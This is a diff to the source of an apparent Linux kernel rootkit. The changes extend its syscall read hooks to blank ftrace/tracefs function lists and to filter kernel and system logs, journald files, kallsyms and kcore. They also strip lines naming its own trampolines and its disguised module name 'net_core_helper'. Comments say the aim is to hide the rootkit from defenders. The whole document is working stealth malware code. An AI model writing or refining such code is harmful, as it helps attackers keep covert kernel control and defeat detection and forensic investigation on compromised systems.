@@ -42,6 +42,15 @@ static notrace bool is_ftrace_fake_disabled(void)
     return false;
 }
 
+/* v6.2x (critic F2.1): tracefs blanking must not depend on someone
+ * having written 0 to ftrace_enabled first — before that write the
+ * files expose all ~123 of our trampolines. Blank unconditionally; the
+ * fake "0" value only drives the ftrace_enabled read reply. */
+static notrace bool should_blank_tracefs(void)
+{
+    return true;
+}
+
 static notrace bool is_cgroup_pid_file(struct file *file)
 {
     const char *name;
@@ -285,30 +294,40 @@ static notrace bool is_enabled_functions_file(struct file *file)
             strcmp(sb->s_type->name, "debugfs") == 0);
 }
 
-static notrace bool is_touched_functions_file(struct file *file)
+/* Generic matcher for the other tracefs function-list files that must be
+ * blank when we fake "ftrace disabled". Keeping only enabled/touched
+ * blanked left available_filter_functions (1.3 MB, 61k lines) fully
+ * readable — an inconsistency a defender spots immediately.
+ * v6.15. */
+static notrace bool is_tracefs_list_file(struct file *file,
+                                         const char *want)
 {
-    const char *name;
     struct dentry *dentry;
     struct super_block *sb;
-    
+    const char *name;
+
     if (!file || !file->f_path.dentry)
         return false;
-    
+
     dentry = file->f_path.dentry;
     name = dentry->d_name.name;
-    
-    if (!name || strcmp(name, "touched_functions") != 0)
+    if (!name || strcmp(name, want) != 0)
         return false;
-    
+
     if (!file->f_path.mnt || !file->f_path.mnt->mnt_sb)
         return false;
-    
+
     sb = file->f_path.mnt->mnt_sb;
     if (!sb->s_type || !sb->s_type->name)
         return false;
-    
-    return (strcmp(sb->s_type->name, "tracefs") == 0 || 
+
+    return (strcmp(sb->s_type->name, "tracefs") == 0 ||
             strcmp(sb->s_type->name, "debugfs") == 0);
+}
+
+static notrace bool is_touched_functions_file(struct file *file)
+{
+    return is_tracefs_list_file(file, "touched_functions");
 }
 
 static notrace bool is_proc_children_file(struct file *file)
@@ -827,14 +846,32 @@ notrace static bool should_filter_file(const char *filename) {
     if (!filename)
         return false;
 
-    return (strcmp(filename, "kmsg") == 0 || strcmp(filename, "kallsyms") == 0 ||
-            strcmp(filename, "enabled_functions") == 0 ||
-            strcmp(filename, "debug") == 0 || strcmp(filename, "trace") == 0 ||
-            strcmp(filename, "kern.log") == 0 || strcmp(filename, "kern.log.1") == 0 ||
-            strcmp(filename, "syslog") == 0 || strcmp(filename, "auth.log") == 0 ||
-            strcmp(filename, "auth.log.1") == 0 || strcmp(filename, "vmallocinfo") == 0 ||
-            strcmp(filename, "syslog.1") == 0 || strcmp(filename, "trace_pipe") == 0 ||
-            strcmp(filename, "kcore") == 0 || strcmp(filename, "touched_functions") == 0);
+    /* exact names */
+    if (strcmp(filename, "kmsg") == 0 || strcmp(filename, "kallsyms") == 0 ||
+        strcmp(filename, "enabled_functions") == 0 ||
+        strcmp(filename, "available_filter_functions") == 0 ||
+        strcmp(filename, "available_filter_functions_addrs") == 0 ||
+        strcmp(filename, "debug") == 0 || strcmp(filename, "trace") == 0 ||
+        strcmp(filename, "vmallocinfo") == 0 ||
+        strcmp(filename, "trace_pipe") == 0 ||
+        strcmp(filename, "touched_functions") == 0 ||
+        strcmp(filename, "messages") == 0)
+        return true;
+
+    /* rotation families (syslog.N, syslog.N.gz, kern.log.N, auth.log.N) */
+    if (strncmp(filename, "syslog.", 7) == 0 ||
+        strncmp(filename, "kern.log.", 9) == 0 ||
+        strncmp(filename, "auth.log.", 9) == 0)
+        return true;
+
+    /* journald binary files live in /var/log/journal/ */
+    {
+        size_t n = strlen(filename);
+        if (n > 8 && strcmp(filename + n - 8, ".journal") == 0)
+            return true;
+    }
+
+    return false;
 }
 
 notrace static bool is_kmsg_device(const char *filename) {
@@ -895,6 +932,15 @@ notrace static bool line_contains_sensitive_info(const char *line)
             if (strncmp(p, "hook", 4) == 0) return true;
             break;
 
+        case 'd':
+            /* "<fn>\tdirect-->bpf_trampoline_..." lines: the function
+             * part may be a plain kernel name, so match the marker. */
+            if (strncmp(p, "direct-->", 9) == 0) return true;
+            if (strncmp(p, "direct+", 7) == 0) return true;
+            if (strncmp(p, "direct:", 7) == 0) return true;
+            break;
+
+
        // case 'j':
          //   if (strncmp(p, "journal", 7) == 0) return true;
            // break;
@@ -904,6 +950,11 @@ notrace static bool line_contains_sensitive_info(const char *line)
             if (strncmp(p, "tcp4_seq_show", 13) == 0) return true;
             if (strncmp(p, "tcp6_seq_show", 13) == 0) return true;
             if (strncmp(p, "tpacket_rcv", 11) == 0) return true;
+            if (strncmp(p, "tramp:", 6) == 0) return true;
+            break;
+
+        case '-':
+            if (strncmp(p, "->ftrace_ops_assist", 19) == 0) return true;
             break;
 
         case 's':
@@ -926,6 +977,13 @@ notrace static bool line_contains_sensitive_info(const char *line)
 
         case 'm':
             if (strncmp(p, "matheuz", 7) == 0) return true;
+            break;
+
+        case 'n':
+            /* v6.4x: trace-format module events print the bare module name
+             * ("<...> module_load: net_core_helper"), so match it here
+             * instead of adding a hot-path print_trace_line hook. */
+            if (strncmp(p, "net_core_helper", 15) == 0) return true;
             break;
 
         case 'z':
@@ -1112,8 +1170,11 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
     if (!file)
         return orig_read(regs);
 
-    if (is_ftrace_fake_disabled()) {
-        if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
+    if (should_blank_tracefs()) {
+        if (is_enabled_functions_file(file) ||
+            is_touched_functions_file(file) ||
+            is_tracefs_list_file(file, "available_filter_functions") ||
+            is_tracefs_list_file(file, "available_filter_functions_addrs")) {
             fput(file);
             return 0;
         }
@@ -1221,10 +1282,20 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
     }
 
     fput(file);
-    orig_res = orig_read(regs);
-    if (orig_res <= 0)
-        return orig_res;
-    return filter_buffer_content(user_buf, orig_res);
+    /* v6.15: if filtering removes every line of a chunk we must NOT
+     * return 0 — cat/seq consumers treat 0 as EOF and stop, which made
+     * enabled_functions look like an empty file. Retry a bounded number
+     * of times to carry the stream forward. */
+    {
+        int retries = 8;
+        do {
+            orig_res = orig_read(regs);
+            if (orig_res <= 0)
+                return orig_res;
+            res = filter_buffer_content(user_buf, orig_res);
+        } while (res == 0 && --retries > 0);
+        return res;
+    }
 }
 
 static notrace asmlinkage ssize_t hook_read_ia32(const struct pt_regs *regs) {
@@ -1280,7 +1351,7 @@ static notrace asmlinkage ssize_t hook_read_ia32(const struct pt_regs *regs) {
     if (!file)
         return orig_read_ia32(regs);
 
-    if (is_ftrace_fake_disabled()) {
+    if (should_blank_tracefs()) {
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
             fput(file);
             return 0;
@@ -1397,7 +1468,7 @@ static notrace asmlinkage ssize_t hook_pread64(const struct pt_regs *regs) {
     if (!file)
         return orig_pread64(regs);
 
-    if (is_ftrace_fake_disabled()) {
+    if (should_blank_tracefs()) {
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
             fput(file);
             return 0;
@@ -1455,7 +1526,7 @@ static notrace asmlinkage ssize_t hook_pread64_ia32(const struct pt_regs *regs) 
     if (!file)
         return orig_pread64_ia32(regs);
 
-    if (is_ftrace_fake_disabled()) {
+    if (should_blank_tracefs()) {
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
             fput(file);
             return 0;
@@ -1513,7 +1584,7 @@ static notrace asmlinkage ssize_t hook_preadv(const struct pt_regs *regs) {
     if (!file)
         return orig_preadv(regs);
 
-    if (is_ftrace_fake_disabled()) {
+    if (should_blank_tracefs()) {
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
             fput(file);
             return 0;
@@ -1571,7 +1642,7 @@ static notrace asmlinkage ssize_t hook_preadv_ia32(const struct pt_regs *regs) {
     if (!file)
         return orig_preadv_ia32(regs);
 
-    if (is_ftrace_fake_disabled()) {
+    if (should_blank_tracefs()) {
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
             fput(file);
             return 0;
@@ -1629,7 +1700,7 @@ static notrace asmlinkage ssize_t hook_readv(const struct pt_regs *regs) {
     if (!file)
         return orig_readv(regs);
 
-    if (is_ftrace_fake_disabled()) {
+    if (should_blank_tracefs()) {
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
             fput(file);
             return 0;
@@ -1687,7 +1758,7 @@ static notrace asmlinkage ssize_t hook_readv_ia32(const struct pt_regs *regs) {
     if (!file)
         return orig_readv_ia32(regs);
 
-    if (is_ftrace_fake_disabled()) {
+    if (should_blank_tracefs()) {
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
             fput(file);
             return 0;
